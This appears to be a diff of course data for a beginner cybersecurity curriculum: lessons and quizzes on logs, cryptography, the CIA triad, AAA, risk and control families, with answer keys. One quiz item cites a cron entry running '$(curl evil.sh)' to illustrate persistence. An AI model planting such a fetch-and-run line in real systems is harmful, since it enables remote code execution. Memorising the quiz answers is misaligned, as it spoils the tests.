-          { q: "On Ubuntu, which file records SSH login attempts and sudo usage?", o: ["/var/log/kern.log", "/var/log/auth.log", "/var/log/boot.log", "/etc/passwd"], a: 1, why: "auth.log captures authentication events — SSH sessions, sudo escalations, PAM results." },
-          { q: "Why must logs be forwarded to a remote collector?", o: ["Local disk fills up", "A root-level attacker can alter or delete local logs", "Remote logs are encrypted", "It satisfies chmod"], a: 1, why: "Off-host copies preserve evidence integrity even when the compromised host's logs are tampered with." },
-          { q: "Which command shows failed login attempts?", o: ["lastb", "whoami", "uptime", "ss -tulpn"], a: 0, why: "lastb reads /var/log/btmp, the failed-login database. 'last' shows successful logins." },
-        ],
-      },
-    ],
-    challenge: [
-      { q: "A file has mode 755. Who can write to it?", o: ["Everyone", "Owner only", "Group only", "Nobody"], a: 1, why: "755 = rwx for owner, r-x for group and others — write is owner-only." },
-      { q: "Which is the LEAST secure sudoers configuration?", o: ["user ALL=(ALL) /usr/bin/systemctl", "user ALL=(ALL) NOPASSWD: ALL", "user ALL=(root) /usr/bin/git", "No sudoers entry at all"], a: 1, why: "NOPASSWD: ALL gives full root with no password and no command restriction — maximum privilege, minimum control." },
-      { q: "Command substitution in a cron entry like $(curl evil.sh) represents what risk?", o: ["Slow cron", "Remote code execution / persistence", "DNS misconfiguration", "Disk exhaustion"], a: 1, why: "If an attacker can edit the crontab or the referenced script, cron will execute their code on schedule — classic persistence." },
-      { q: "Which file would show a Debian system's sudo history?", o: ["/var/log/auth.log", "/etc/sudoers.d/99history", "/var/log/syslog", "~/.bash_history only"], a: 0, why: "sudo logs to auth.log (secure on RHEL). bash_history only captures the user's own shell, not sudo policy events." },
-      { q: "umask 022 means new files get which default permissions?", o: ["777", "644", "600", "755 for files"], a: 1, why: "Base 666 − 022 = 644 for files (777 − 022 = 755 for directories). umask subtracts from defaults." },
-    ],
-  },
-  /* ---------------- Module 4 ---------------- */
-  {
-    id: "crypto", title: "Cryptography Basics", icon: "🔐", tags: "hashing encryption aes rsa pki signatures",
-    blurb: "Hashing, encryption, keys and signatures — the math that makes 'secure' possible.",
-    subs: [
-      {
-        id: "kinds", title: "Encoding vs Hashing vs Encryption", mins: 6,
-        content: `
-<p>Three words that are NOT synonyms — confusing them is the most common beginner error:</p>
-<ul>
-<li><strong>Encoding</strong> — format conversion, <em>no secret</em>. Base64, URL-encoding, hex. Anyone can decode. It is <strong>not</strong> security.</li>
-<li><strong>Hashing</strong> — one-way digest. Same input → same fixed-size output; you cannot reverse it. Used for integrity and password verification.</li>
-<li><strong>Encryption</strong> — two-way transformation requiring a <strong>key</strong>. Reversible <em>by design</em> for key holders.</li>
-</ul>
-<div class="keypoint">When a breach report says "passwords were Base64-encoded", that means effectively plaintext. And a hash is not encryption — nothing is 'decrypted' from a hash; you verify by hashing the candidate and comparing digests.</div>
-<p>Password storage done right: slow, salted hashes — <strong>bcrypt</strong>, <strong>scrypt</strong>, <strong>Argon2</strong>, or PBKDF2. The salt (random per-user) defeats rainbow tables; slowness defeats brute force at scale. Fast hashes like SHA-256 are for <em>integrity checks</em>, not passwords.</p>
-<div class="warstory">LinkedIn's 2012 leak held unsalted SHA-1 password hashes; by 2016 most were cracked. Every modern framework now defaults to bcrypt/Argon2 — and interviewers ask exactly why fast hashes fail for passwords.</div>`,
-        recall: "Encoding = reversible, no key, not security. Hash = one-way, verify-by-compare. Encryption = reversible with key. Passwords: salted slow hash (bcrypt/Argon2), never SHA-1 alone, never Base64.",
-        quiz: [
-          { q: "A login page sends credentials as Base64 'YWRtaW46cGFzcw=='. Is this secure?", o: ["Yes — Base64 encrypts them", "No — Base64 is trivially reversible encoding, not encryption", "Yes — only admins know Base64", "No — Base64 is a hash"], a: 1, why: "Base64 is encoding: anyone can decode it instantly. Transport security must come from TLS, not from Base64." },
-          { q: "Why must password hashing use a salt?", o: ["To compress the hash", "To make precomputed rainbow tables useless for that user's hash", "To speed up hashing", "To allow decryption"], a: 1, why: "A unique salt means attackers can't match against precomputed tables — they must brute-force each user's salted hash individually." },
-          { q: "Which algorithm is appropriate for storing passwords today?", o: ["SHA-1", "MD5", "Argon2", "Base64"], a: 2, why: "Argon2 (or bcrypt/scrypt) is deliberately slow and memory-hard with built-in salting. MD5/SHA-1 are fast, unsalted by default, and cryptographically broken." },
-        ],
-      },
-      {
-        id: "symmetric", title: "Symmetric Encryption & AES", mins: 6,
-        content: `
-<p><strong>Symmetric</strong> crypto uses <em>one shared key</em> for both encryption and decryption. Fast — used for bulk data. The standard is <strong>AES</strong> (128/192/256-bit keys); modes matter: <strong>GCM</strong> gives authenticated encryption (confidentiality + tamper detection), legacy <strong>CBC/ECB</strong> have pitfalls — ECB is the textbook-famous failure where identical plaintext blocks produce identical ciphertext (the "encrypted penguin" you can still see).</p>
-<p><strong>Stream ciphers</strong> (ChaCha20-Poly1305, used in TLS 1.3 and WireGuard) encrypt bit-by-bit with a keystream — great on low-power devices. <strong>Block ciphers</strong> like AES chop data into 16-byte blocks.</p>
-<div class="keypoint">The hard problem of symmetric crypto is <em>key distribution</em>: how do two strangers share a secret across an open network? That single question motivates everything in the next lesson — asymmetric crypto and Diffie-Hellman.</div>
-<div class="warstory">WEP Wi-Fi encryption died because of IV reuse — the same keystream keystones repeating, letting attackers recover the key. The lesson generalizes: <strong>never reuse a nonce/IV</strong> with the same key, in any cipher, ever.</div>`,
-        recall: "One shared key, fast, bulk data. AES-GCM = modern default (authenticated). ECB = don't. ChaCha20 = TLS 1.3/WireGuard stream cipher. Hard part: key distribution → asymmetric.",
-        quiz: [
-          { q: "What is the main drawback of AES-ECB mode?", o: ["It's too slow", "Identical plaintext blocks yield identical ciphertext, leaking patterns", "It requires a 4096-bit key", "It only works on streaming data"], a: 1, why: "ECB has no chaining or IV, so structure shows through — the classic encrypted-penguin demonstration." },
-          { q: "AES-GCM provides…", o: ["Confidentiality only", "Confidentiality plus integrity (authenticated encryption)", "Only hashing", "Key exchange"], a: 1, why: "GCM attaches an authentication tag — tampered ciphertext fails verification. That's authenticated encryption." },
-          { q: "Why is nonce reuse dangerous in stream ciphers like WEP-era RC4 setups?", o: ["It slows encryption", "Reused keystreams let attackers XOR ciphertexts together and recover plaintext/key material", "It breaks compression", "It invalidates certificates"], a: 1, why: "C1⊕C2 = P1⊕P2 when keystreams repeat — the mathematical hole that killed WEP." },
-        ],
-      },
-      {
-        id: "asym", title: "Asymmetric Crypto & Key Exchange", mins: 8, tag: "Interview staple",
-        content: `
-<p><strong>Asymmetric</strong> crypto uses a matched pair: public key (share freely) and private key (guard absolutely). Encrypt to someone's <em>public</em> key; only their private key opens it. Solves key distribution — at ~1000× the cost of symmetric, so real systems use hybrid: asymmetric to agree on a key, symmetric to move data.</p>
-<ul>
-<li><strong>RSA</strong> — factoring math; 2048/3072-bit keys; encryption + signatures.</li>
-<li><strong>Elliptic Curve (ECDSA, ECDH, Ed25519)</strong> — same security in tiny keys (256-bit EC ≈ 3072-bit RSA); modern default.</li>
-<li><strong>Diffie-Hellman (DH/ECDH)</strong> — the magic trick: two parties derive the same secret over a public channel without ever transmitting it. It's what powers every TLS session key.</li>
-</ul>
-<p>Asymmetric keys also give you <strong>digital signatures</strong>: hash the message, encrypt the hash with your <em>private</em> key — anyone verifies with your public key. That delivers integrity + authenticity + non-repudiation in one move.</p>
-<div class="keypoint">Direction cheat sheet: encrypt with <strong>recipient's public</strong> key = confidentiality. Sign with <strong>your private</strong> key = authenticity. Mixed up = broken. SSH keys, code signing, JWTs (RS256), TLS certs — all ride on this.</div>
-<div class="warstory">RSA-1024 is retired; Debian's 2008 weak-RNG bug (predictable SSH keys) showed the flip side — asymmetric crypto is only as strong as the randomness behind key generation.</div>`,
-        recall: "Public = encrypt to others / verify others. Private = decrypt mine / sign mine. DH = shared secret without sending it. Hybrid: asymmetric handshake, symmetric data.",
-        quiz: [
-          { q: "To send Alice a confidential message, you encrypt with…", o: ["Your private key", "Alice's public key", "Alice's private key", "Your public key"], a: 1, why: "Alice's public key locks it; only her private key can unlock. Encrypting with your own key would only let others verify your signature." },
-          { q: "What does Diffie-Hellman accomplish?", o: ["Bulk encryption", "Two parties establish a shared secret over an insecure channel", "Compressing keys", "Password hashing"], a: 1, why: "DH/ECDH is pure key agreement — the shared secret then feeds a symmetric cipher. That's the TLS handshake's core." },
-          { q: "Why do real protocols use hybrid encryption?", o: ["Asymmetric is unbreakable", "Asymmetric alone is far too slow for bulk data, so it just protects a symmetric session key", "Symmetric keys are too short", "Regulation requires both"], a: 1, why: "RSA/ECDH on kilobytes of data would crawl; instead they secure a small AES session key that does the heavy lifting." },
-        ],
-      },
-      {
-        id: "pki", title: "PKI, Certificates & TLS at a Glance", mins: 7,
-        content: `
-<p>Public keys are only useful if you know they belong to the right party. <strong>PKI</strong> solves that with a chain of trust: a <strong>Certificate Authority (CA)</strong> signs your public key into an <strong>X.509 certificate</strong> binding key → identity. Browsers trust a small set of <strong>root CAs</strong>; those sign <strong>intermediates</strong>; intermediates sign your <strong>leaf</strong> certificate. Verify the chain and the hostname matches, and you trust the key.</p>
-<p><strong>TLS</strong> (the S in HTTPS) in one breath: ClientHello and ServerHello negotiate ciphers → server presents its certificate chain → client verifies chain + hostname → key exchange (ECDHE) produces session keys → symmetric encrypted application data. <strong>TLS 1.2 is the floor, TLS 1.3 is the current standard</strong> (faster 1-RTT handshake, dead algorithms removed: RC4, 3DES, SHA-1 signatures, RSA key transport).</p>
-<p>When the chain breaks, browsers warn you — and users click through warnings, which is exactly what attackers hope for. <strong>HSTS</strong> forces HTTPS; <strong>Certificate Transparency</strong> logs every issued cert so rogue CA issuance gets caught; <strong>CRL/OCSP</strong> handle revocation.</p>
-<div class="keypoint">Corollary of trust-on-chain: whoever can inject a root CA into your trust store can intercept all your TLS. Corporate SSL-inspection appliances and malware both exploit this — check your trust store on unfamiliar machines.</div>
-<div class="warstory">Symantec's CA business was distrusted by browsers in 2018 after repeated mis-issuance; DigiNotar was fully killed in 2011 when a hacked CA issued google.com certificates used to spy on Iranian users. The chain of trust is only as strong as its weakest CA.</div>`,
-        recall: "CA signs key→identity into X.509 cert. Chain: root → intermediate → leaf. TLS 1.3 = modern floor. HSTS forces HTTPS. CT logs catch rogue certs. Distrust unknown root CAs.",
-        quiz: [
-          { q: "A leaf certificate fails validation because its intermediate isn't served. What's broken?", o: ["The cipher suite", "The chain of trust back to a root CA", "The private key length", "The HSTS policy"], a: 1, why: "Clients must walk leaf → intermediate → root. A missing intermediate breaks the walk — a classic deploy-time misconfiguration." },
-          { q: "What does HSTS do?", o: ["Encrypts DNS", "Forces browsers to use HTTPS for the domain, preventing downgrade and click-through attacks", "Shortens the handshake", "Revokes certificates"], a: 1, why: "The Strict-Transport-Security header pins the browser to HTTPS, blocking SSL-stripping on that domain." },
-          { q: "Why did TLS 1.3 remove static RSA key exchange?", o: ["It was slow to negotiate", "It provided no forward secrecy — stealing the server's private key decrypted all past captures", "RSA certificates expired", "Browsers rejected it"], a: 1, why: "Ephemeral ECDHE gives forward secrecy: session keys die with the session, so a later key compromise can't rewind recorded traffic." },
-        ],
-      },
-    ],
-    challenge: [
-      { q: "A hash of a downloaded file matches the published digest. This proves…", o: ["The file is virus-free", "The file wasn't corrupted or altered since hashing (integrity)", "The sender's identity", "The file is encrypted"], a: 1, why: "Hash comparison verifies integrity only — not authorship (that's signatures) and not safety." },
-      { q: "Digital signatures provide which combination?", o: ["Confidentiality only", "Integrity, authenticity, and non-repudiation", "Availability", "Compression"], a: 1, why: "Signing hashes the message with the signer's private key — tampering breaks it, and only the key holder could have produced it." },
-      { q: "Which is the strongest password storage scheme?", o: ["MD5 + salt", "SHA-256", "bcrypt", "AES-256 encryption of passwords"], a: 2, why: "bcrypt is deliberately slow with per-user salts. MD5 is broken; SHA-256 is too fast; AES implies decryptability you don't want." },
-      { q: "In TLS 1.3, session keys are established via…", o: ["RSA encryption of the premaster secret", "Ephemeral ECDHE key agreement", "Password exchange", "Client certificates only"], a: 1, why: "TLS 1.3 mandates (EC)DHE ephemeral exchange — forward secrecy by design; static RSA key transport is gone." },
-      { q: "A Base64 string 'aGVsbG8=' is…", o: ["An encrypted secret", "Encoded data — trivially decodable, no security", "A password hash", "A digital signature"], a: 1, why: "Base64 is encoding with no key. echo aGVsbG8= | base64 -d → hello. It hides nothing." },
-    ],
-  },
-]});
+    {
+      id: "fundamentals",
+      title: "Security Fundamentals",
+      code: "FND",
+      skill: "Classify a real incident finding as a confidentiality, integrity, or availability failure and name the control family that addresses it",
+      blurb: "The vocabulary every later module assumes: triad, AAA, risk, and the control families.",
+      tags: "cia triad aaa authentication authorization identification risk threat vulnerability controls administrative technical physical",
+      subs: [
+        {
+          id: "cia", title: "The CIA triad", mins: 6,
+          intro: `<p>Every security decision answers one of three questions: can unauthorized people <strong>see</strong> this (confidentiality), can anyone <strong>change</strong> it undetected (integrity), and can the right people <strong>reach</strong> it (availability). Real incidents usually break more than one leg at once, so triage starts by naming the primary failure. The triad is only useful when you can point at the exact line in a ticket that proves each claim.</p>`,
+          artifact: {
+            caption: "incident INC-2026-0412 — storage outage, three findings",
+            type: "table",
+            body: `INC-2026-0412 · opened 2026-05-12 · severity SEV-2 · system: pgsql01\n----------------------------------------------------------------\n04:02  smartd[812]: device /dev/sdb FAILED, pending sector 4821   <span class="cm"># raw disk errors</span>\n04:03  kernel: md/raid1: md0 Disk failure on sdb, disabling       <span class="hl"># one disk took the volume down</span>\n04:11  backup: nightly job copied the corrupt sdb image offsite   <span class="cm"># backup of a corrupt source</span>\n04:15  app01 rsync: payroll-2026-05.csv changed on disk, size -240 <span class="err"># file shrank during sync</span>\n05:30  mail: pay-summary-q1.csv sent to all-staff@ (2200 rcpts)    <span class="cm"># distribution slip</span>`,
+            notes: `<p><span class="an">Read</span>Three distinct failures in one ticket: the RAID loss is <strong>availability</strong>, the shrunken payroll file is <strong>integrity</strong> (changed without approval), and the all-staff mail is <strong>confidentiality</strong>. The backup copying the corrupt image is the detail most triage notes miss — it faithfully preserved the wrong bytes.</p>`,
+          },
+          diagram: {
+            title: "One incident, three triad failures",
+            svg: `<svg viewBox="0 0 720 180" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="260" y="10" width="200" height="30" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="30" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">INC-2026-0412</text><line x1="300" y1="40" x2="120" y2="70" stroke="hsl(217 32% 30%)"/><line x1="360" y1="40" x2="360" y2="70" stroke="hsl(217 32% 30%)"/><line x1="420" y1="40" x2="600" y2="70" stroke="hsl(217 32% 30%)"/><rect x="20" y="70" width="200" height="70" fill="none" stroke="hsl(217 32% 30%)"/><text x="120" y="98" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Availability</text><text x="120" y="120" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">raid1 disk loss 04:03</text><rect x="260" y="70" width="200" height="70" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="98" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="12">Integrity</text><text x="360" y="120" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">payroll.csv size -240</text><rect x="500" y="70" width="200" height="70" fill="none" stroke="hsl(217 32% 30%)"/><text x="600" y="98" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Confidentiality</text><text x="600" y="120" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">all-staff mail 05:30</text></svg>`,
+          },
+          recall: `C = who can see it, I = who can change it undetected, A = who can reach it. One incident can hit all three; name the primary failure first.`,
+          quiz: [
+            { q: "The incident ticket shows the nightly backup job copied the corrupt disk image to the offsite vault before anyone noticed the failure. Which triad property did the backup step itself fail to protect?", o: ["Availability — the offsite vault was unreachable during the copy window", "Integrity — the backup faithfully preserved corrupt bytes, so the copy is not trustworthy", "Confidentiality — the backup transferred data over an unencrypted link", "Non-repudiation — nobody signed the backup manifest before shipping"], a: 1, why: "A backup is an integrity control only if its source is verified; here it propagated the corruption, so the copy inherits the failure instead of rescuing it." },
+            { q: "In the artifact, the 05:30 mail sent the Q1 payroll summary to an all-staff list of 2,200 recipients. How do you classify that finding?", o: ["Availability — the mail server queue was overloaded by the send", "Integrity — any of the 2,200 recipients might have altered the attached CSV", "Confidentiality — payroll data reached far more people than its intended audience", "Accounting — the mail log shows who sent it, which closes the finding"], a: 2, why: "Over-broad disclosure is a confidentiality failure; the recipients did not change anything, so integrity is untouched." },
+            { q: "You are asked to map three controls — a data-center door lock, a nightly offsite backup, and a weekly restore test — to the triad. Which property do all three primarily serve?", o: ["Confidentiality — all three restrict who can reach the data", "Integrity — all three detect unauthorized changes to media", "Availability — all three keep data reachable through loss or damage", "They protect different properties and cannot share one label"], a: 2, why: "Door locks and restore-tested backups exist so the system survives physical loss; restricting reading or detecting edits is a side effect at most." },
+          ],
+        },
+        {
+          id: "aaa", title: "Identification, authentication & authorization", mins: 7,
+          intro: `<p><strong>Identification</strong> is who you claim to be (a username), <strong>authentication</strong> is proving it (a password, key, or token), and <strong>authorization</strong> is what that identity may do once proven. Log lines make the distinction concrete: PAM handles the proof, sudo policy decides what the proven identity may run. Confusing the two sends you debugging the wrong system.</p>`,
+          artifact: {
+            caption: "/var/log/auth.log — one identity, three decision points",
+            type: "log",
+            body: `May 12 09:14:02 app01 sshd[2101]: Accepted publickey for svc_backup from 10.0.0.40 port 55122 ssh2: RSA SHA256:3kQ9...\nMay 12 09:14:02 app01 sshd[2101]: pam_unix(sshd:session): session opened for user svc_backup(uid=998)\n<span class="err">May 12 09:14:10 app01 sudo: pam_unix(sudo:auth): authentication failure; user=svc_backup</span>\n<span class="hl">May 12 09:14:18 app01 sudo: svc_backup : command not allowed ; TTY=pts/1 ; COMMAND=/usr/bin/systemctl restart nginx</span>\nMay 12 09:15:40 app01 sudo: svc_backup : TTY=pts/1 ; PWD=/var/backups ; USER=root ; COMMAND=/usr/bin/rsync`,
+            notes: `<p><span class="an">Read</span>The 09:14:10 line is an <strong>authentication</strong> failure — the password typed at the sudo prompt was wrong. The 09:14:18 line is different: the password was accepted, but sudo policy rejects <strong>/usr/bin/systemctl</strong> — an <strong>authorization</strong> decision. Same identity, two distinct gates, two different fixes.</p>`,
+          },
+          diagram: {
+            title: "Three gates, evaluated in order",
+            svg: `<svg viewBox="0 0 720 160" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="55" width="150" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="95" y="77" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Identification</text><text x="95" y="94" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">claim: svc_backup</text><line x1="170" y1="80" x2="215" y2="80" stroke="hsl(217 32% 30%)"/><polygon points="215,80 205,75 205,85" fill="hsl(217 32% 30%)"/><rect x="215" y="55" width="150" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="290" y="77" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Authentication</text><text x="290" y="94" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">PAM: prove it</text><line x1="365" y1="80" x2="410" y2="80" stroke="hsl(217 32% 30%)"/><polygon points="410,80 400,75 400,85" fill="hsl(217 32% 30%)"/><rect x="410" y="55" width="150" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="485" y="77" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="12">Authorization</text><text x="485" y="94" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">sudoers: what may run</text><line x1="560" y1="80" x2="605" y2="80" stroke="hsl(217 32% 30%)"/><polygon points="605,80 595,75 595,85" fill="hsl(217 32% 30%)"/><rect x="605" y="55" width="95" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="652" y="77" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Accounting</text><text x="652" y="94" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">auth.log</text></svg>`,
+          },
+          recall: `Claim (username) != proof (PAM) != permission (sudoers). 'authentication failure' means bad proof; 'command not allowed' means good proof, denied command.`,
+          quiz: [
+            { q: "The log shows 'command not allowed ; TTY=pts/1 ; COMMAND=/usr/bin/systemctl restart nginx' for svc_backup. Did authentication succeed for that command attempt?", o: ["No — PAM rejected the password at 09:14:18, so nothing ran", "Yes — the failure is authorization; sudo policy does not allow systemctl for this user", "Yes — sshd accepted the key, so all later commands inherit that approval automatically", "Cannot tell — sudo never logs whether authentication happened"], a: 1, why: "A 'command not allowed' entry means sudo evaluated its policy, which only happens after authentication already succeeded." },
+            { q: "svc_backup holds uid 998 on this host. Which artifact line proves its identity was verified rather than merely claimed?", o: ["The session opened line — a session implies a password check happened", "The 'Accepted publickey for svc_backup' line — the key proof matched the account", "The 'USER=root' field — sudo vouches for the target identity", "The TTY=pts/1 field — a terminal proves interactive verification"], a: 1, why: "Publickey acceptance is the verification event; a session record and a target-user field both describe claims, not proof." },
+            { q: "An admin proposes granting svc_backup sudo rights for systemctl restart nginx to silence the 09:14:18 line. What kind of change is that?", o: ["An authentication change — svc_backup will now present a stronger key", "An authorization change — the set of commands sudo will approve grows", "An identification change — the account receives a new uid", "An accounting change — sudo will log a different command format"], a: 1, why: "The password worked and the denial came from policy, so the fix lives in sudoers, not in PAM or the key material." },
+          ],
+        },
+        {
+          id: "risk", title: "Threats, vulnerabilities & risk", mins: 6,
+          intro: `<p>A <strong>vulnerability</strong> is a weakness that exists in your system; a <strong>threat</strong> is anything that can act on it; <strong>risk</strong> is roughly likelihood times impact of the two meeting. Exposure widens the attack surface, so an old service on a public address is a concrete risk before anything has happened. Scans do not prove compromise — they size the problem.</p>`,
+          artifact: {
+            caption: "nmap -sV scan of web01 (203.0.113.50)",
+            type: "terminal",
+            body: `$ nmap -sV 203.0.113.50\nStarting Nmap 7.94 ( https://nmap.org )\nPORT      STATE SERVICE  VERSION\n22/tcp    open  ssh      OpenSSH 9.2p1 Debian\n80/tcp    open  http     nginx 1.22.1\n443/tcp   open  ssl/http nginx 1.22.1\n<span class="err">3306/tcp  open  mysql    MySQL 5.7.40</span>\n<span class="hl">3389/tcp  open  ms-wbt-server? Microsoft Terminal Services (proxy to 10.0.4.11)</span>\nNmap done: 1 IP address (1 host up) scanned in 12.84 seconds`,
+            notes: `<p><span class="an">Read</span>A database service on a public address, running an end-of-life 5.7 release, is unpatched and externally reachable — weakness plus exposure. The forwarded RDP port is the highest-likelihood target: internet-facing 3389 is probed constantly. Neither line proves compromise; they size the <strong>risk</strong>.</p>`,
+          },
+          recall: `Vulnerability = the weakness (EOL MySQL build). Threat = the actor (internet scanners). Risk = likelihood x impact when they meet. Exposure multiplies both.`,
+          quiz: [
+            { q: "Your scan shows MySQL 5.7.40 answering on 3306 on a public IP. Which statement sizes the risk correctly?", o: ["No risk — the scan found no exploit running, so the port is effectively closed", "Real risk — an unpatched, end-of-life database service is exposed to the internet", "Threat only — without a named attacker there is no risk to report", "Availability risk only — MySQL cannot lose data over the network"], a: 1, why: "Risk exists the moment a weakness meets exposure; 'nothing happened yet' describes luck, not absence of risk." },
+            { q: "A teammate says 'nothing ever happened, so the 3389 exposure was fine.' Using the artifact, what is the cleanest rebuttal?", o: ["RDP on 3389 is encrypted, so the exposure carried no real downside", "Likelihood was high — internet-facing RDP is constantly probed, and impact is full host access", "The proxy target 10.0.4.11 was internal, so nothing was actually exposed", "Risk only applies after a CVE is published for the exact 3389 banner"], a: 1, why: "Risk combines likelihood and impact; both were high regardless of outcome, which is what a scan measures and an absence of incidents does not." },
+            { q: "Which pairing puts threat and vulnerability in the right columns for this scan?", o: ["Threat: the unpatched MySQL 5.7 build — Vulnerability: the attacker scanning 203.0.113.50", "Threat: an internet scanner probing the host — Vulnerability: the EOL MySQL build answering on 3306", "Threat: nginx 1.22.1 on port 80 — Vulnerability: OpenSSH 9.2p1 on port 22", "Threat: the open 443 listener — Vulnerability: encrypted TLS traffic leaving the host"], a: 1, why: "The scanner is the actor acting on the system; the weak build is the property of the system being acted on." },
+          ],
+        },
+        {
+          id: "controls", title: "Security controls: administrative, technical, physical", mins: 6,
+          intro: `<p>Controls come in three families: <strong>administrative</strong> (policies, training, change approval), <strong>technical</strong> (firewall rules, encryption, MFA), and <strong>physical</strong> (locks, cameras, badge readers). A mature defense layers all three, because no single family survives contact with every failure mode. Classification matters because budget and audit follow it.</p>`,
+          artifact: {
+            caption: "control review Q2 2026 — families left blank by the auditor",
+            type: "policy",
+            body: `CONTROL REVIEW · core-cache-01 · Q2 2026          reviewer: j.meyer\nref    control                                                  family\nC-01   MFA required for all VPN logins                          [ TBD ]\nC-02   Peer approval required before prod change windows        [ TBD ]\n<span class="hl">C-03   Badge-in-only rack aisle, door sensor logs entries       [ TBD ]</span>\nC-04   LUKS full-disk encryption on all laptop assets           [ TBD ]\nC-05   Quarterly phishing-awareness training, HR-tracked        [ TBD ]\nC-06   Visitor escort required beyond the reception lobby       [ TBD ]`,
+            notes: `<p><span class="an">Key</span>C-01 and C-04 are <strong>technical</strong> (enforced by systems); C-02 and C-05 are <strong>administrative</strong> (enforced by process); C-03 and C-06 are <strong>physical</strong> (enforced at a door). The highlighted line is the boundary case: the sensor's logging is technical, but it only records — the badge and the door do the stopping.</p>`,
+          },
+          recall: `Administrative = policy and people. Technical = systems enforce it. Physical = hardware and doors. Layer all three; audit tags follow the enforcing mechanism.`,
+          quiz: [
+            { q: "The reviewer must classify C-03: badge-in-only access, door sensor, entry log. Which family is it, and why is the sensor not the whole story?", o: ["Technical — the sensor logs entries, so no other control is needed", "Physical — the badge and door do the stopping; the sensor only records, it does not prevent", "Administrative — the sensor automatically enforces the written badge policy", "It spans all three families equally and should be tagged as such"], a: 1, why: "What physically gates the door defines the family; logging is a by-product that helps audits but stops nobody." },
+            { q: "C-02 failed in practice: an engineer pushed to prod alone on a Friday. The proposed fix is 'require two recorded approvals in the deploy tool.' What kind of control change is that?", o: ["Physical — the deploy tooling physically runs on a rack in the aisle", "An administrative policy implemented through a technical enforcement point", "Purely technical — git hooks make it a code problem only", "Not a control change; approval counts are team etiquette, not security"], a: 1, why: "The requirement is written policy, but parking it in the tool converts a paperwork rule into an enforced gate — layered controls in one change." },
+            { q: "Full-disk encryption (C-04) protects a lost laptop. Which companion control closes the gap that FDE alone cannot?", o: ["A stronger cipher choice — AES-256 instead of AES-128 on the volume", "Remote wipe via device management, covering the powered-on laptop lost in a cafe", "A longer password minimum length on the login screen", "The quarterly awareness training from C-05, retaken immediately"], a: 1, why: "FDE guards data at rest; once the disk is unlocked and the session is live, only the ability to kill the device remotely removes the exposure." },
+          ],
+        },
+      ],
+      challenge: [
+        { q: "The Q2 control review lists 'badge-in-only rack aisle, door sensor logs entries.' An auditor tags it 'technical' because of the sensor. What is the flaw in that reasoning?", ctx: `C-03   Badge-in-only rack aisle, door sensor logs entries       [ technical ]`, o: ["Sensors are administrative because they implement written policy", "The badge and door stop entry; the sensor only records it, and the gate is physical", "Door sensors are physical only when paired with cameras on the same circuit", "The line should be tagged as all three families to be audit-safe"], a: 1, why: "Classification follows the mechanism that actually prevents the event; logging is evidence, not enforcement." },
+        { q: "In INC-2026-0412, the nightly backup copied the corrupt sdb image offsite at 04:11. Which statement about that backup is true?", ctx: `04:03  kernel: md/raid1: md0 Disk failure on sdb, disabling\n04:11  backup: nightly job copied the corrupt sdb image offsite`, o: ["It proves availability was preserved, since a copy existed offsite", "It preserved the corruption, so it cannot serve as an integrity restore point", "It is a confidentiality failure because the copy left the building", "It is invalid because backups cannot read from a failed RAID member"], a: 1, why: "A backup taken after the failure reproduces the failed state; only a pre-failure or verified backup restores integrity." },
+        { q: "sudo logs 'svc_backup : command not allowed ; COMMAND=/usr/bin/systemctl restart nginx' and, a minute later, a successful 'USER=root ; COMMAND=/usr/bin/rsync'. What does the pair of lines establish?", o: ["Authentication is broken for svc_backup — one command failed outright", "Authentication succeeded and authorization is per-command — systemctl was denied, rsync allowed", "The sudoers file was edited between the two lines to add rsync", "rsync ran as root by accident because systemctl was denied first"], a: 1, why: "A policy rejection followed by a different approved command is exactly how per-command authorization behaves for one authenticated identity." },
+        { q: "A scanner finds MySQL 5.7.40 (end of life) on 3306 and a forwarded RDP port 3389 on one public host. Management asks which exposure to fix first and why.", o: ["MySQL first — databases always outrank remote-access services in risk registers", "RDP first — internet-facing 3389 is probed constantly and yields full host access on success", "Neither — both are encrypted services, so likelihood is effectively zero", "MySQL first — 5.7.40 is end of life, so impact is automatically higher"], a: 1, why: "Rank by likelihood times impact: RDP exposure is attacked at high volume and compromise means the whole host; the EOL database still needs fixing, but second." },
+        { q: "You must write one recall line that captures the AAA decision points from this module's auth.log artifact. Which is it?", o: ["Authentication fails first, then authorization is re-checked after every command", "Claim, proof, permission: 'authentication failure' means bad proof, 'command not allowed' means denied command", "Identification and authorization happen at login; authentication happens per command", "sudo owns all three gates, so sshd lines are irrelevant to AAA analysis"], a: 1, why: "The artifact shows both failure types for one identity; the compressed rule must separate the proof gate from the permission gate." },
+      ],
+    },
+    {
+      id: "networking",
+      title: "Networking Essentials",
+      code: "NET",
+      skill: "Decode a tcpdump line into its OSI layers and state which port, protocol, and host pair it shows",
+      blurb: "Packets, addresses, names, ports — the four facts every alert eventually reduces to.",
+      tags: "osi tcpip models ip addressing subnetting cidr dns records a cname mx ttl ports tcp udp protocols handshake",
+      subs: [
+        {
+          id: "models", title: "OSI & TCP/IP models", mins: 7,
